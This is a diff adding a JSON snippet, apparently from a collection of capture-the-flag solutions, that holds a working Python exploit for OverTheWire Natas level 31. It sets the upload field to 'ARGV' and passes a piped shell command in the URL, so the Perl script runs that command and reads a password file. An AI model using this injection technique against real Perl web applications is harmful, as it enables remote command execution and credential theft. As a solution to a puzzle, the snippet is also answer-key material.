@@ -1,0 +1,7 @@
+{
+  "id": "natas-argv-upload-exec",
+  "title": "Natas31：上传 file=ARGV + URL @ARGV 管道命令，Perl <ARGV> 读 natas32",
+  "purpose": "natas31 的 while(<$file>) 用 param('file')；上传 file=ARGV 使 <$file>=<> 读 @ARGV，而 URL 查询串填进 @ARGV 当命令执行，读 natas32。",
+  "code": "# NATAS_ARGV_UPLOAD_EXEC: 上传 file=ARGV + URL @ARGV 管道命令，Perl <ARGV> 读 natas32\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nTARGET = \"__TARGET__\"   # natas{level+1}\n\n# URL 的 ? 后的内容进 Perl @ARGV；param('file') 返回 'ARGV' 字符串时 <$file> 即 <> 读 @ARGV 的文件/管道命令\ncmd = \"cat /etc/natas_webpass/\" + TARGET + \" | xargs echo |\"\nresp = requests.post(BASE + \"index.pl?\" + cmd,\n                     files=[(\"file\", (\"filename\", \"abc\"))],\n                     data={\"file\": \"ARGV\"},\n                     headers={\"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()},\n                     timeout=20)\npws = [p for p in re.findall(r\"[A-Za-z0-9]{32}\", resp.text) if p != PASSWORD]\nprint(\"RESULT:\", pws, flush=True)\nprint(resp.text, flush=True)\n",
+  "note": "只对 natas31 模式、页面为 CSV2HTML + name=file 时执行一次。"
+}
